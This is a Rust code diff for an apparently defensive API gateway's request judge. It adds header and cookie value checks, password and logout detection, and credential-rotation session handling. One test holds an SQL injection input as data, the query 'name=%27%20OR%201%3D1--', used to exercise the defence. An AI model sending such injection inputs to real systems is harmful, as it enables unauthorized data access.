@@ -11,10 +11,11 @@ use std::time::{Duration, Instant};
 use futures_util::{StreamExt, stream};
 use xshield_core::context::trace::{TRACE_PATH_BYTES_MAX, TraceFunction};
 use xshield_core::context::{
-    Attempt, Conclusion, ContextKind, DecisionPath, DecisionRecord, FINGERPRINT_SLOTS_MAX,
-    FINGERPRINTS_PER_SLOT_MAX, FieldCount, IdentityRole, JevRecord, LoginUnbound, Mode, ObjectMap,
-    ObservationSummary, Observed, OnJevUnavailable, Outcome, PublicAccess, Reliability, Resolved,
-    SessionCredential, ShapeField, SiteSpec, Skip, Tier, Trace, TraceSession, TraceValue,
+    Attempt, Conclusion, ContextKind, Continued, DecisionPath, DecisionRecord,
+    FINGERPRINT_SLOTS_MAX, FINGERPRINTS_PER_SLOT_MAX, FieldCount, Fresh, IdentityRole, JevRecord,
+    LoginUnbound, Mode, ObjectMap, ObservationSummary, Observed, OnJevUnavailable, Outcome,
+    PublicAccess, Reliability, Resolved, SessionCredential, ShapeField, SiteSpec, Skip, Tier,
+    Trace, TraceSession, TraceValue,
 };
 use xshield_core::kind::{Rules, Shown, Used, declares};
 use xshield_core::path_template::is_templatable;
@@ -34,13 +35,15 @@ use crate::state::{
     Answers, Batched, JudgeError, Prompt, StateFunction, StateInput, StateValue, build_states,
     conclude, parse_response, request_body,
 };
+use crate::subject;
 use crate::tiers;
 use crate::trace::{
     Place, cut, entry_trace, recent_trace, redacted_path, redacted_query, value_entry,
 };
 use crate::values::{
-    ExtractedRequest, ResponseFacts, ResponseValue, extract_request, extract_response_facts,
-    is_id_like, json_unescape, path_segment, percent_decode, value_kind,
+    ExtractedRequest, RequestValue, ResponseFacts, ResponseValue, extract_headers, extract_request,
+    extract_response_facts, is_header_at, is_id_like, json_unescape, path_segment, percent_decode,
+    value_kind,
 };
 
 /// Jev calls allowed per session per minute (docs/02 section 2.5).
@@ -88,6 +91,10 @@ pub struct RequestFacts<'a> {
     pub route: Option<&'a Resolved>,
     /// The request's header names, lower case, as the decision row keeps them.
     pub request_headers: &'a [String],
+    /// The request's headers with their values, names in lower case, one entry per occurrence. Only
+    /// a value with a special character becomes a request value (docs/01 section 1.3); the decision
+    /// row still keeps only the names (`request_headers`).
+    pub headers: &'a [(String, String)],
     /// The values of the method override headers the request carries (`X-HTTP-Method-Override`,
     /// `X-HTTP-Method`, `X-Method-Override`), one per occurrence, as sent (docs/07 section 7.9.18).
     /// Empty when the request has none.
@@ -126,6 +133,11 @@ pub struct Judgement {
     /// Whether this request's response must teach nothing because a truncated
     /// request had more than [`TOKENS_MAX`] distinct tokens.
     pub skip_learning: bool,
+    /// Whether the request carried a password field, or its values were not all read so it may
+    /// have. The edge hands it back in the [`Observation`] of this request's response only: a
+    /// credential that response issues starts a new session instead of continuing the old one
+    /// (docs/01 section 1.2). Meaningful only when the request is forwarded.
+    pub password: bool,
 }
 
 /// A response the origin returned, for [`Judge::observe`].
@@ -167,6 +179,8 @@ pub struct Observation<'a> {
     pub echo: &'a [Digest16],
     /// Whether this response must teach nothing (see [`Judgement::skip_learning`]).
     pub skip_learning: bool,
+    /// Whether the request carried a password field (see [`Judgement::password`]).
+    pub password: bool,
 }
 
 #[derive(Default)]
@@ -373,6 +387,9 @@ struct Turn<'a> {
     /// Why the held login that should have started the credential's session did not (docs/07 section
     /// 7.4.3). Set for a credential that no session holds; the trace of an entry keeps it.
     unbound: Option<LoginUnbound>,
+    /// Set when this request is the first to arrive under a credential the origin reissued to the
+    /// session; the trace of the request keeps it.
+    continued: Option<Continued>,
     extracted: &'a ExtractedRequest,
     prepared_values: &'a [PreparedValue<'a>],
     unplaceable: bool,
@@ -787,6 +804,7 @@ impl<J: JevPort> Judge<J> {
                 typed: Vec::new(),
                 echo: Vec::new(),
                 skip_learning: false,
+                password: false,
             };
         }
         let entry = logical.and_then(|path| site.matching_entry(path));
@@ -807,16 +825,65 @@ impl<J: JevPort> Judge<J> {
             request.body,
         );
         settle_values(&mut extracted, resolved);
+        let password = carries_password(&extracted);
         let tuning = Tuning::new(site, self.jev.default_timeout());
         let path = resolved.logical_path();
         let unplaceable = tuning.objects.judges_public_access() && !is_templatable(path);
+        let site_entry = self.site(site.name());
+        // A credential that no session holds starts its session from the JSON login response that
+        // issued it, when one is held, on any path (docs/01 section 1.7). This runs before anything
+        // reads the session, so a session that does start is created already knowing what the login
+        // returned. The credential is recognized only by a live session: one the origin answered
+        // earlier, or the one the login just started (docs/01 section 1.2). Any other credential is
+        // judged as no credential, so a made-up one cannot push real sessions out of the store or draw
+        // a Jev budget of its own.
+        let mut session_id = None;
+        let mut unbound = None;
+        let mut continued = None;
+        let mut admin = false;
+        if let (Some(id), Some(token)) = (credential_id, credential_token_digest) {
+            let mut guard = site_entry.lock();
+            // A credential the origin reissued to a live session is another key of that session: it
+            // names the session's context, not one of its own (docs/01 section 1.2).
+            let resolved = guard.store.resolve(id, request.now_ms);
+            if let Some(found) = resolved {
+                session_id = Some(found.id);
+                continued = found.first_use.then_some(Continued::Issued);
+            }
+            if resolved.is_none()
+                && guard
+                    .store
+                    .has_claimable_login(site.name(), &token, request.now_ms)
+            {
+                guard = self.ensure_room_for(&site_entry, guard, 1, request.now_ms);
+            }
+            let before = guard.store.len();
+            if resolved.is_none() {
+                unbound =
+                    guard
+                        .store
+                        .start_from_login(site.name(), id, origin, token, request.now_ms);
+                session_id = guard.store.contains(&id, request.now_ms).then_some(id);
+            }
+            admin = session_id
+                .and_then(|id| guard.store.existing(id, request.now_ms))
+                .is_some_and(|session| session.identity().is_admin());
+            self.sync_store(before, &mut guard.store);
+        }
+        let unrecognized = credential_id.is_some() && session_id.is_none();
+        // The headers and cookies with a special character join the request values, except those
+        // this session already had allowed (docs/01 section 1.3).
+        let context = session_id.or_else(|| entry.map(|_| address));
+        self.add_header_values(&site_entry, context, site, request, &tuning, &mut extracted);
+        // A header or a cookie value is no object position: the map places nothing at it.
         let prepared_values: Vec<PreparedValue<'_>> = extracted
             .values
             .iter()
             .map(|value| {
                 let digest = self.key.mac("value", value.value.as_bytes());
                 let placed = request_place(tuning.objects, request.method, path, &value.at);
-                let unplaced = !value.inert && unplaceable && placed.key.is_none();
+                let unplaced =
+                    !value.inert && unplaceable && placed.key.is_none() && !is_header_at(&value.at);
                 let slot = placed.slot(request.method, path, &value.at);
                 let request_object = tuning.objects.class_of(&slot);
                 PreparedValue {
@@ -828,37 +895,6 @@ impl<J: JevPort> Judge<J> {
                 }
             })
             .collect();
-        let site_entry = self.site(site.name());
-        // A credential that no session holds starts its session from the JSON login response that
-        // issued it, when one is held, on any path (docs/01 section 1.7). This runs before anything
-        // reads the session, so a session that does start is created already knowing what the login
-        // returned. The credential is recognized only by a live session: one the origin answered
-        // earlier, or the one the login just started (docs/01 section 1.2). Any other credential is
-        // judged as no credential, so a made-up one cannot push real sessions out of the store or draw
-        // a Jev budget of its own.
-        let mut session_id = None;
-        let mut unbound = None;
-        let mut admin = false;
-        if let (Some(id), Some(token)) = (credential_id, credential_token_digest) {
-            let mut guard = site_entry.lock();
-            if !guard.store.contains(&id, request.now_ms)
-                && guard
-                    .store
-                    .has_claimable_login(site.name(), &token, request.now_ms)
-            {
-                guard = self.ensure_room_for(&site_entry, guard, 1, request.now_ms);
-            }
-            let before = guard.store.len();
-            unbound = guard
-                .store
-                .start_from_login(site.name(), id, origin, token, request.now_ms);
-            session_id = guard.store.contains(&id, request.now_ms).then_some(id);
-            admin = session_id
-                .and_then(|id| guard.store.existing(id, request.now_ms))
-                .is_some_and(|session| session.identity().is_admin());
-            self.sync_store(before, &mut guard.store);
-        }
-        let unrecognized = credential_id.is_some() && session_id.is_none();
         let cache_key = self.cache_key(request, resolved, &extracted.values, tuning.objects, admin);
         let function = function_view(
             tuning.objects,
@@ -886,6 +922,7 @@ impl<J: JevPort> Judge<J> {
             address,
             origin,
             unbound,
+            continued,
             extracted: &extracted,
             prepared_values: &prepared_values,
             unplaceable,
@@ -951,6 +988,7 @@ impl<J: JevPort> Judge<J> {
             typed: if forward { typed } else { Vec::new() },
             echo: if forward { echo } else { Vec::new() },
             skip_learning: forward && skip_learning,
+            password,
         }
     }
 
@@ -989,7 +1027,13 @@ impl<J: JevPort> Judge<J> {
         let (session, limit_key): (&SessionContext, Digest16) = match turn.session_id {
             Some(id) => {
                 if let Some(existing) = guard.store.existing(id, request.now_ms) {
-                    (existing, session_limit_key.unwrap_or(address_limit_key))
+                    // A session that was reissued a credential counts its calls under one key,
+                    // whichever of its credentials the request carries (docs/02 section 2.5).
+                    let key = existing
+                        .budget()
+                        .or(session_limit_key)
+                        .unwrap_or(address_limit_key);
+                    (existing, key)
                 } else {
                     effective_session = None;
                     record.session.clear();
@@ -1060,6 +1104,7 @@ impl<J: JevPort> Judge<J> {
             // A credential no session holds was judged in its address; the reason its login did not bind
             // is still the one the entry records (docs/01 section 1.7).
             login_unbound: session.login_unbound().or(turn.unbound),
+            continued: turn.continued,
         });
         let function = turn.function.as_ref();
         trace.function = function.and_then(FunctionView::trace);
@@ -1123,7 +1168,10 @@ impl<J: JevPort> Judge<J> {
                 key: value.key.as_deref(),
                 segment: path_segment(&value.at),
             };
-            let seen = session.lookup_digest(&prepared.digest);
+            // A header or cookie value is never matched against what the origin showed: it names
+            // no object, and an origin that reflects it proves nothing.
+            let header = is_header_at(&value.at);
+            let seen = session.lookup_digest(&prepared.digest).filter(|_| !header);
             // The state and the trace both take their sources from this one
             // ranking, so `seen_as[j]` and `sources[j]` always name the same origin.
             let ranked = seen
@@ -1152,7 +1200,7 @@ impl<J: JevPort> Judge<J> {
             );
             // A value no position governs is neither verified nor an attempt: the map cannot say
             // where it sits, so Jev decides it, and the trace labels it unplaced.
-            let verified = !value.inert && !unplaced && judged.verified;
+            let verified = !value.inert && !unplaced && !header && judged.verified;
             // An attempt goes to Jev marked as one; the gateway never allows it on its own.
             let attempt = judged.attempt.filter(|_| !value.inert && !unplaced);
             if !verified {
@@ -1453,6 +1501,15 @@ impl<J: JevPort> Judge<J> {
         {
             return;
         }
+        // The header and cookie values that were judged with the request are kept as well, so the
+        // same value does not call Jev again (docs/01 section 1.3).
+        let headers: Vec<Digest16> = turn
+            .extracted
+            .values
+            .iter()
+            .filter(|value| is_header_at(&value.at))
+            .map(|value| self.header_digest(value))
+            .collect();
         let mut guard = turn.site.lock();
         if session_id.is_none() && !guard.store.contains(&turn.address, request.now_ms) {
             guard = self.ensure_room_for(turn.site, guard, 1, request.now_ms);
@@ -1467,12 +1524,11 @@ impl<J: JevPort> Judge<J> {
             ),
         };
         if let Some(session) = session {
-            session.cache_allow(
-                *turn.cache_key,
-                request.now_ms,
-                tuning.cache_ms,
-                request_number(request.request_id),
-            );
+            let source = request_number(request.request_id);
+            session.cache_allow(*turn.cache_key, request.now_ms, tuning.cache_ms, source);
+            for digest in headers {
+                session.cache_allow(digest, request.now_ms, tuning.cache_ms, source);
+            }
         }
         self.sync_store(before, &mut guard.store);
     }
@@ -1533,6 +1589,55 @@ impl<J: JevPort> Judge<J> {
             return Err("JEV_CALL_LIMIT");
         }
         Ok(snapshot)
+    }
+
+    /// The key a header or cookie value that Jev allowed is kept under in the session's allow
+    /// cache: the position (which holds the header or cookie name) and the value.
+    fn header_digest(&self, value: &RequestValue) -> Digest16 {
+        self.key.mac(
+            "header-allow",
+            format!("{}\0{}", value.at, value.value).as_bytes(),
+        )
+    }
+
+    /// Appends the request's header and cookie values to `extracted`, leaving out each one the
+    /// session (or the address context of an entry request) already had allowed with the same name
+    /// and value, so a stable value does not call Jev on every request (docs/01 section 1.3).
+    fn add_header_values(
+        &self,
+        site_entry: &SiteEntry,
+        context: Option<Digest16>,
+        site: &SiteSpec,
+        request: &RequestFacts<'_>,
+        tuning: &Tuning<'_>,
+        extracted: &mut ExtractedRequest,
+    ) {
+        let found = extract_headers(request.headers, site.session(), tuning.secret_words);
+        if found.is_empty() {
+            return;
+        }
+        let digests: Vec<Digest16> = found
+            .iter()
+            .map(|value| self.header_digest(value))
+            .collect();
+        // With the allow cache off, an entry an earlier setting left in the session is not used.
+        let allowed: Vec<bool> = {
+            let mut guard = site_entry.lock();
+            let context = context.filter(|_| tuning.cache_ms > 0);
+            match context.and_then(|id| guard.store.existing(id, request.now_ms)) {
+                Some(session) => digests
+                    .iter()
+                    .map(|digest| session.cached_allow(digest, request.now_ms).is_some())
+                    .collect(),
+                None => vec![false; digests.len()],
+            }
+        };
+        extracted.values.extend(
+            found
+                .into_iter()
+                .zip(allowed)
+                .filter_map(|(value, allowed)| (!allowed).then_some(value)),
+        );
     }
 
     /// The allow cache key: the method, the logical path and the request values.
@@ -1652,9 +1757,14 @@ impl<J: JevPort> Judge<J> {
             .map(|credential| credential_token(site, credential))
             .filter(|secret| !secret.is_empty());
         let shown_path = redacted_path(resolved.logical_path(), secret);
+        // A sighting is displayed by this text, not by `request`: the session holds the credential
+        // only as a digest, so once the credential is reissued under another one (an alias), a text
+        // built from the raw path could no longer be scrubbed of it.
+        let shown_request = format!("{} {shown_path}", observation.method);
         let request_id = request_number(observation.request_id);
         let source = Source {
             request: &request,
+            shown: (shown_request != request).then_some(shown_request.as_str()),
             request_id,
             at_ms: observation.now_ms,
         };
@@ -1664,15 +1774,30 @@ impl<J: JevPort> Judge<J> {
             .iter()
             .map(|value| self.key.mac("value", value.value.as_bytes()))
             .collect();
-        let active_credential = observation
+        let request_credential = observation
             .credential
-            .filter(|credential| success && !credential.is_empty());
-        let credential_id =
-            active_credential.map(|credential| self.session_key(site.name(), credential));
+            .filter(|credential| !credential.is_empty());
+        let active_credential = request_credential.filter(|_| success);
+        // The session key of the request's credential, whatever the status: a redirect that reissues
+        // a credential continues the session too (docs/01 section 1.2).
+        let raw_id = request_credential.map(|credential| self.session_key(site.name(), credential));
+        let credential_id = active_credential.and(raw_id);
         let credential_token_digest = active_credential.filter(|_| entry).map(|credential| {
             self.key
                 .mac("value", credential_token(site, credential).as_bytes())
         });
+        // The user this response declares, when it declares exactly one (B1), and the boundaries that
+        // need no store: another subject (B2), a password login (B3), a logout (B4).
+        let response_user = SessionIdentity::from_prepared(&prepared_claims).user_digest();
+        let rotation = Rotation::of(
+            site,
+            request_credential,
+            issued,
+            observation.password,
+            resolved.logical_path(),
+        );
+        let budget_key =
+            request_credential.map(|credential| self.key.mac("session", credential.as_bytes()));
         let address_id = (success && entry && !observation.client.is_empty())
             .then(|| self.address_key(site.name(), observation.client));
         let shape_keys = shape.map(|shape| {
@@ -1729,11 +1854,23 @@ impl<J: JevPort> Judge<J> {
         if self.total_sessions.load(Ordering::Acquire) + 2 > SESSIONS_MAX {
             let recognizes_credential =
                 entry && (declared_user || !site.objects().declares_user_identity());
+            let known_now = raw_id.and_then(|id| guard.store.owner_of(&id, observation.now_ms));
+            // B1 below ends the session of a response that declares another user: the request's
+            // credential and the issued one then need sessions of their own.
+            let known_now = known_now.filter(|context| {
+                !(success
+                    && site.objects().declares_user_identity()
+                    && response_user.is_some_and(|user| {
+                        guard
+                            .store
+                            .user_of(context, observation.now_ms)
+                            .is_some_and(|held| held != user)
+                    }))
+            });
             let mut will_have_seeded = false;
             let mut needed = 0usize;
-            if let Some(id) = credential_id {
-                let already = guard.store.contains(&id, observation.now_ms);
-                if already {
+            if success && raw_id.is_some() {
+                if known_now.is_some() {
                     will_have_seeded = true;
                 } else if recognizes_credential {
                     will_have_seeded = true;
@@ -1746,21 +1883,85 @@ impl<J: JevPort> Judge<J> {
             {
                 needed += 1;
             }
-            if let Some(id) = issued_id
-                && !guard.store.contains(&id, observation.now_ms)
-                && (!will_have_seeded || Some(id) != credential_id)
-            {
-                needed += 1;
+            if let Some(id) = issued_id {
+                // An issued credential that continues a session, or that another session or the
+                // same one already holds, opens no session of its own.
+                let owner = guard.store.owner_of(&id, observation.now_ms);
+                let aliased = known_now.is_some()
+                    && rotation.cut.is_none()
+                    && rotation.may_continue(raw_id, issued_id);
+                let opens = match owner {
+                    None => !aliased && (!will_have_seeded || Some(id) != raw_id),
+                    Some(owner) => owner != id && Some(owner) != known_now,
+                };
+                if opens {
+                    needed += 1;
+                }
             }
             if needed > 0 {
                 guard = self.ensure_room_for(&site_entry, guard, needed, observation.now_ms);
             }
         }
         let before = guard.store.len();
+        // Which session the request's credential belongs to now (the lock may have been released
+        // above, and global eviction may have taken it).
+        let mut known = raw_id.and_then(|id| guard.store.owner_of(&id, observation.now_ms));
+        let mut fresh = None;
+        // B1: a 2xx response that declares another user than the session's ends that session, with
+        // every credential of it. The response is then judged for a credential no session holds.
+        if success
+            && site.objects().declares_user_identity()
+            && let (Some(context), Some(user)) = (known, response_user)
+            && guard
+                .store
+                .user_of(&context, observation.now_ms)
+                .is_some_and(|held| held != user)
+        {
+            guard.store.remove_session(&context);
+            known = None;
+            fresh = Some(Fresh::Identity);
+        }
+        // The issued credential: a reissue that continues the session, or a session of its own.
+        // `issued_learn` is the session the response is learned into for it.
+        let mut issued_learn = issued_id;
+        if let (Some(context), Some(id), Some(budget)) = (known, issued_id, budget_key)
+            && rotation.may_continue(raw_id, issued_id)
+        {
+            let owner = guard.store.owner_of(&id, observation.now_ms);
+            if let Some(cut) = rotation.cut {
+                fresh = Some(cut);
+            } else if owner == Some(context) && id != context {
+                issued_learn = None;
+            } else if owner.is_none() {
+                if guard
+                    .store
+                    .add_alias(context, id, budget, observation.now_ms)
+                {
+                    issued_learn = None;
+                }
+            } else if guard
+                .store
+                .take_alias_from_other(&id, context, observation.now_ms)
+            {
+                fresh = Some(Fresh::Shared);
+            }
+        } else if let (Some(context), Some(id)) = (known, issued_id)
+            && raw_id == issued_id
+            && id != context
+            && rotation.cut.is_none()
+            && guard.store.owner_of(&id, observation.now_ms) == Some(context)
+        {
+            // The origin sets the credential the request carried again, and it is already another
+            // key of the session (a sliding cookie): learning into it by its own id would take it
+            // out of the alias table and open an empty context under it.
+            issued_learn = None;
+        }
         // The origin recognizes the request's credential (docs/01 section 1.2) when it answers an entry
         // with 2xx and the site has no user identity position, or, with one, when the response declares a
-        // user that survived echo filtering.
-        if let (Some(id), Some(token)) = (credential_id, credential_token_digest)
+        // user that survived echo filtering. A credential that is another key of a session is
+        // recognized already.
+        if known.is_none()
+            && let (Some(id), Some(token)) = (credential_id, credential_token_digest)
             && (declared_user || !site.objects().declares_user_identity())
         {
             guard
@@ -1769,7 +1970,11 @@ impl<J: JevPort> Judge<J> {
         }
         // Only a credential that has a live session, one the origin answered earlier or one just recognized,
         // learns from this response (docs/01 section 1.2). Any other is judged as no credential.
-        let seeded_id = credential_id.filter(|id| guard.store.contains(id, observation.now_ms));
+        // The context that held the credential before this response is also the one it learns into
+        // when the reissue above pushed the credential out as the oldest alias of a full context.
+        let seeded_id = credential_id
+            .and_then(|id| guard.store.owner_of(&id, observation.now_ms))
+            .or(credential_id.and(known));
         if let Some((route, signature, shape)) = shape_keys {
             summary.shape = insert_shape_if_new(&mut guard.shapes, route, signature, shape);
         }
@@ -1805,7 +2010,7 @@ impl<J: JevPort> Judge<J> {
             new_values = Some(added);
         }
         let mut exposure_users: Vec<Option<Digest16>> = Vec::with_capacity(2);
-        for id in [seeded_id, issued_id].into_iter().flatten() {
+        for id in [seeded_id, issued_learn].into_iter().flatten() {
             let session = guard.store.session(id, origin, observation.now_ms);
             let added = session.remember_digests(&source, &values, &value_digests);
             session.declare_identity_prepared(&prepared_claims);
@@ -1820,13 +2025,18 @@ impl<J: JevPort> Judge<J> {
                 request_id,
                 at_ms: observation.now_ms,
             });
-            if entry && session.pass_entry(resolved.logical_path(), observation.now_ms, request_id)
-            {
+            // The entries a session passed are only shown, so the path is kept as it may be shown.
+            if entry && session.pass_entry(&shown_path, observation.now_ms, request_id) {
                 summary.entry_passed = true;
             }
         }
         self.sync_store(before, &mut guard.store);
         drop(guard);
+        summary.fresh = fresh;
+        if issued_learn.is_none() {
+            // The credential continued a session: no session was issued.
+            summary.issued_session = None;
+        }
 
         for user_digest in exposure_users {
             summary.exposure = exposure::exposure(
@@ -2072,6 +2282,84 @@ fn redaction_secret<'a>(site: Option<&SiteSpec>, request: &RequestFacts<'a>) -> 
     (!secret.is_empty()).then_some(secret)
 }
 
+/// What decides, without the store, whether a credential a response issues continues the session of
+/// the credential the request carried (docs/01 section 1.2).
+struct Rotation {
+    /// The boundary the pair of credentials and the request already cross: another subject, a
+    /// password login, a logout. `None` when none is.
+    cut: Option<Fresh>,
+    /// The issued credential is long enough to be a session key, and differs from the request's.
+    long_enough: bool,
+}
+
+impl Rotation {
+    fn of(
+        site: &SiteSpec,
+        request: Option<&str>,
+        issued: Option<&str>,
+        password: bool,
+        path: &str,
+    ) -> Self {
+        let (Some(request), Some(issued)) = (request, issued) else {
+            return Self {
+                cut: None,
+                long_enough: false,
+            };
+        };
+        let old = credential_token(site, request);
+        let new = credential_token(site, issued);
+        let cut = if subject::differs(old, new) {
+            Some(Fresh::Subject)
+        } else if password {
+            Some(Fresh::Login)
+        } else if is_logout_path(path) {
+            Some(Fresh::Logout)
+        } else {
+            None
+        };
+        Self {
+            cut,
+            long_enough: request != issued && new.chars().count() >= LOGIN_CREDENTIAL_CHARS,
+        }
+    }
+
+    /// Whether the issued credential may be taken for another key of the request's session: it is
+    /// a different, long credential. The boundaries decide what happens to it after that.
+    fn may_continue(&self, request: Option<Digest16>, issued: Option<Digest16>) -> bool {
+        self.long_enough && request.is_some() && issued.is_some() && request != issued
+    }
+}
+
+/// Whether the request carried a password field, or may have: a value whose field name or position
+/// names one, or values that were not all read (docs/01 section 1.2).
+fn carries_password(extracted: &ExtractedRequest) -> bool {
+    extracted.truncated
+        || extracted.values.iter().any(|value| {
+            let named = |text: &str| {
+                let lower = text.to_ascii_lowercase();
+                ["password", "passwd", "pwd"]
+                    .iter()
+                    .any(|word| lower.contains(word))
+            };
+            named(&value.at) || value.key.as_deref().is_some_and(named)
+        })
+}
+
+/// Whether `path` ends in a logout: its last non-empty segment, cut at the first dot and without
+/// `-` and `_`, is `logout`, `signout`, `logoff` or `signoff` in any case (docs/01 section 1.2).
+fn is_logout_path(path: &str) -> bool {
+    let Some(segment) = path.rsplit('/').find(|segment| !segment.is_empty()) else {
+        return false;
+    };
+    let name = segment.split('.').next().unwrap_or("");
+    let name: String = name
+        .chars()
+        .filter(|ch| *ch != '-' && *ch != '_')
+        .map(|ch| ch.to_ascii_lowercase())
+        .collect();
+    matches!(name.as_str(), "logout" | "signout" | "logoff" | "signoff")
+}
+
 /// `value` without a leading authentication scheme, such as `Bearer `. A scheme is a token
 /// (RFC 9110 section 11.1), so digits and some symbols may be in it.
 fn without_scheme(value: &str) -> &str {
@@ -2144,8 +2432,8 @@ fn seen_as_texts(
 /// map is of it. A site without tiers reads exactly as it did before tiers.
 fn seen_text(origin: &Origin, object: Option<&str>, tier: Option<(Tier, Reliability)>) -> String {
     let base = match object {
-        Some(kind) => format!("{} @ {} [{kind}]", origin.field, origin.request),
-        None => format!("{} @ {}", origin.field, origin.request),
+        Some(kind) => format!("{} @ {} [{kind}]", origin.field, origin.shown_request()),
+        None => format!("{} @ {}", origin.field, origin.shown_request()),
     };
     match tier {
         Some((tier, reliability)) => format!(
@@ -2665,6 +2953,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             request_id: "req_00000000000000000000000000000002",
             method: "GET",
             path,
@@ -2743,6 +3032,7 @@ mod tests {
             typed: &[],
             echo: &[],
             skip_learning: false,
+            password: false,
         }
     }
 
@@ -3022,6 +3312,7 @@ mod tests {
             typed: &[],
             echo: &[],
             skip_learning: false,
+            password: false,
         }
     }
 
@@ -3039,6 +3330,7 @@ mod tests {
             typed: &verdict.typed,
             echo: &verdict.echo,
             skip_learning: verdict.skip_learning,
+            password: verdict.password,
             ..shown(path, body, credential)
         }
     }
@@ -3271,6 +3563,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("application/json"),
             body: br#"{"userId":"P-0000099"}"#,
@@ -3299,6 +3592,7 @@ mod tests {
                 typed: &judged.typed,
                 echo: &judged.echo,
                 skip_learning: judged.skip_learning,
+                password: judged.password,
             },
         );
         fake.answer("DENY", "BENIGN");
@@ -3339,6 +3633,7 @@ mod tests {
                     route: None,
                     request_headers: &[],
                     method_overrides: &[],
+                    headers: &[],
                     method: "POST",
                     ..get(
                         "/api/session/renew",
@@ -3370,6 +3665,7 @@ mod tests {
                 typed: &renew.typed,
                 echo: &renew.echo,
                 skip_learning: renew.skip_learning,
+                password: renew.password,
             },
         );
         let allowed = judge
@@ -3400,6 +3696,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/xml"),
             body,
@@ -3518,6 +3815,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/plain"),
             body: br#"{"patientId":"P-0000099"}"#,
@@ -3561,6 +3859,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/plain"),
             body: b"{\"patientId\":\"\\u0050-0000099\"}",
@@ -3850,6 +4149,7 @@ mod tests {
             typed: &[],
             echo: &[],
             skip_learning: false,
+            password: false,
         };
         judge.observe(&site, &redeem);
         let verdict = judge
@@ -4077,6 +4377,7 @@ mod tests {
                 typed: &refused.typed,
                 echo: &refused.echo,
                 skip_learning: refused.skip_learning,
+                password: refused.password,
                 ..list_response("alice", 1_000)
             },
         );
@@ -4105,6 +4406,7 @@ mod tests {
                 typed: &refused.typed,
                 echo: &refused.echo,
                 skip_learning: refused.skip_learning,
+                password: refused.password,
                 ..list_response("alice", 1_000)
             },
         );
@@ -4154,6 +4456,7 @@ mod tests {
                 typed: &judged.typed,
                 echo: &judged.echo,
                 skip_learning: judged.skip_learning,
+                password: judged.password,
             },
         );
         assert_eq!(observed.skip, Some(Skip::WouldBlock));
@@ -4332,6 +4635,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             path: "/login",
             content_type: Some("application/json"),
@@ -4363,6 +4667,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "GET",
             path: "/login",
             query: Some("name=Score%20Board"),
@@ -4373,6 +4678,7 @@ mod tests {
                 route: None,
                 request_headers: &[],
                 method_overrides: &[],
+                headers: &[],
                 now_ms: 1_000 + u64::from(index),
                 ..poll
             };
@@ -4386,6 +4692,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             query: Some("name=%27%20OR%201%3D1--"),
             now_ms: 9_000,
             ..poll
@@ -4408,6 +4715,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("application/json"),
             body: br#"{"patient":"42","patient":"7"}"#,
@@ -4491,6 +4799,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             client,
             ..get("/api/patients", Some("id=7"), None, 5_000)
         };
@@ -5501,6 +5810,7 @@ mod tests {
                 typed: &[],
                 echo: &[],
                 skip_learning: false,
+                password: false,
             },
         );
         assert_eq!(judge.session_count(), 1);
@@ -5524,6 +5834,7 @@ mod tests {
                 typed: &[],
                 echo: &[],
                 skip_learning: false,
+                password: false,
             },
         );
         assert_eq!(judge.session_count(), 1, "a plain redirect teaches nothing");
@@ -5554,6 +5865,7 @@ mod tests {
                 typed: &[],
                 echo: &[],
                 skip_learning: false,
+                password: false,
             },
         );
         let verdict = judge
@@ -5586,6 +5898,7 @@ mod tests {
             typed: &[],
             echo: &[],
             skip_learning: false,
+            password: false,
         }
     }
 
@@ -6047,6 +6360,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             request_id: RID,
             method: "POST",
             path: "/login",
@@ -6152,6 +6466,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("application/octet-stream"),
             body: b"\x00\x01data",
@@ -6357,6 +6672,7 @@ mod tests {
                 typed: &forged.typed,
                 echo: &forged.echo,
                 skip_learning: forged.skip_learning,
+                password: forged.password,
                 ..list_response("forged-credential-2", 0)
             },
         );
@@ -6511,6 +6827,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             path: "/login",
             content_type: Some("application/json"),
@@ -6559,6 +6876,7 @@ mod tests {
                 typed: &[],
                 echo: &[],
                 skip_learning: false,
+                password: false,
             },
         );
         let request = get(
@@ -6577,6 +6895,7 @@ mod tests {
                     route: None,
                     request_headers: &[],
                     method_overrides: &[],
+                    headers: &[],
                     now_ms: 2_000,
                     ..request.clone()
                 },
@@ -6837,6 +7156,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             request_id: "req_00000000000000000000000000000003",
             method: "POST",
             path: "/api/patients/7/notes",
@@ -7938,15 +8258,16 @@ mod tests {
             "a response without a role declares none"
         );
 
-        // The next identity response replaces the user, so a switch of organization needs no new
-        // login. A kind that response does not declare is kept.
+        // The next identity response that declares another user starts the context over (docs/01
+        // section 1.2, B1): what the session was shown and the role it had belong to the first
+        // user. Only the new user is known now, and the role is not carried over.
         judge.observe(&site, &home_for("alice", br#"{"doctor":{"id":"DR-C"}}"#));
         let switched = judge
             .judge(&site, &get("/api/patients", None, Some("alice"), 3))
             .await;
         let switched_tag = identity_of(&switched.record).expect("alice still shows an identity");
         assert_ne!(switched_tag.user, tag.user);
-        assert_eq!(switched_tag.role.as_deref(), Some("admin"));
+        assert_eq!(switched_tag.role, None, "the first user's role is not kept");
     }
